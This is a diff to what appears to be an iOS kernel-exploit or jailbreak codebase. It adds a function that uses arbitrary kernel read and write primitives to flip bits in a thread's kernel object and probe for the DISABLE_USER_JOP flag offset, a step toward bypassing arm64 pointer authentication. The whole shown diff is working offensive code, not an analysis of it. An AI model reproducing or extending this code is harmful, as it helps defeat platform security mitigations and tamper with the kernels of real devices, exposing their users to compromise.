@@ -344,6 +344,111 @@ bool pac_probe_ios17_slot_with_mask(uint32_t flagOff, uint32_t clearMask)
     return pac_probe_ios17_slot_pair(flagOff, clearMask, 0, 0);
 }
 
+bool pac_probe_disable_user_jop_candidates(const uint32_t *offs, const uint32_t *masks, int count,
+                                           uint32_t *outOff, uint32_t *outMask)
+{
+    if (outOff) *outOff = 0;
+    if (outMask) *outMask = 0;
+    g_pacLastProbeDiag[0] = '\0';
+
+    if (!gIsPACSupported || terminus_is_active() || pac_is_local_active()) {
+        return false;
+    }
+    if (!offs || !masks || count <= 0) {
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "tss:empty");
+        return false;
+    }
+
+    mach_port_t pacThread = MACH_PORT_NULL;
+    kern_return_t kr = thread_create(mach_task_self_, &pacThread);
+    if (kr != KERN_SUCCESS || !MACH_PORT_VALID(pacThread)) {
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "tss:tc=0x%x", kr);
+        return false;
+    }
+
+    uint64_t pacThreadAddr = task_get_ipc_port_kobject(task_self(), pacThread);
+    if (!is_kaddr_valid(pacThreadAddr)) {
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "tss:kobj");
+        pac_cleanup(pacThread, MACH_PORT_NULL, NULL);
+        return false;
+    }
+
+    arm_thread_state64_internal baseState;
+    memset(&baseState, 0, sizeof(baseState));
+    mach_msg_type_number_t stateCnt = ARM_THREAD_STATE64_COUNT;
+    kr = thread_get_state(pacThread, ARM_THREAD_STATE64, (thread_state_t)&baseState, &stateCnt);
+    if (kr != KERN_SUCCESS) {
+        memset(&baseState, 0, sizeof(baseState));
+    }
+    if (baseState.__sp < 0x100000000ULL) {
+        baseState.__sp = 0x100002000ULL;
+    }
+
+    // Baseline check: on an arm64 caller, XNU allows thread_set_state onto our
+    // own thread only while DISABLE_USER_JOP remains set on pacThread.
+    arm_thread_state64_internal testState = baseState;
+    kern_return_t baseKr = thread_set_state(pacThread, ARM_THREAD_STATE64,
+                                            (thread_state_t)&testState, ARM_THREAD_STATE64_COUNT);
+    if (baseKr != KERN_SUCCESS) {
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "tss:base=0x%x", baseKr);
+        pac_cleanup(pacThread, MACH_PORT_NULL, NULL);
+        return false;
+    }
+
+    int tested = 0;
+    for (int i = 0; i < count; i++) {
+        uint32_t off = offs[i];
+        uint32_t mask = masks[i];
+        if (off < 0x40U || (off & 3U) != 0 || mask == 0 || __builtin_popcount(mask) != 1 ||
+            pac_slot_aliases_known_field(off)) {
+            continue;
+        }
+        uint64_t q = kread64(pacThreadAddr + (off & ~7ULL));
+        if (is_kaddr_valid(q)) {
+            continue;
+        }
+        uint32_t orig = kread32(pacThreadAddr + off);
+        if ((orig & mask) != mask) {
+            continue;
+        }
+        tested++;
+
+        kwrite32(pacThreadAddr + off, orig & ~mask);
+        testState = baseState;
+        kern_return_t clearKr = thread_set_state(pacThread, ARM_THREAD_STATE64,
+                                                 (thread_state_t)&testState, ARM_THREAD_STATE64_COUNT);
+        kwrite32(pacThreadAddr + off, orig);
+
+        if (clearKr == KERN_PROTECTION_FAILURE) {
+            testState = baseState;
+            kern_return_t restKr = thread_set_state(pacThread, ARM_THREAD_STATE64,
+                                                    (thread_state_t)&testState, ARM_THREAD_STATE64_COUNT);
+            if (restKr == KERN_SUCCESS) {
+                if (outOff) *outOff = off;
+                if (outMask) *outMask = mask;
+                snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "tss=0x%x/%x", off, mask);
+                pac_cleanup(pacThread, MACH_PORT_NULL, NULL);
+                return true;
+            }
+            snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "0x%x/%x:rest=0x%x", off, mask, restKr);
+        }
+    }
+
+    if (g_pacLastProbeDiag[0] == '\0') {
+        snprintf(g_pacLastProbeDiag, sizeof(g_pacLastProbeDiag), "tss:miss(n=%d)", tested);
+    }
+    pac_cleanup(pacThread, MACH_PORT_NULL, NULL);
+    return false;
+}
+
+bool pac_probe_disable_user_jop_slot(uint32_t flagOff, uint32_t bitMask)
+{
+    uint32_t verifiedOff = 0;
+    uint32_t verifiedMask = 0;
+    return pac_probe_disable_user_jop_candidates(&flagOff, &bitMask, 1, &verifiedOff, &verifiedMask) &&
+           verifiedOff == flagOff && verifiedMask == bitMask;
+}
+
 void pac_invalidate_thread_keys(void)
 {
     pthread_mutex_lock(&g_pacCacheLock);
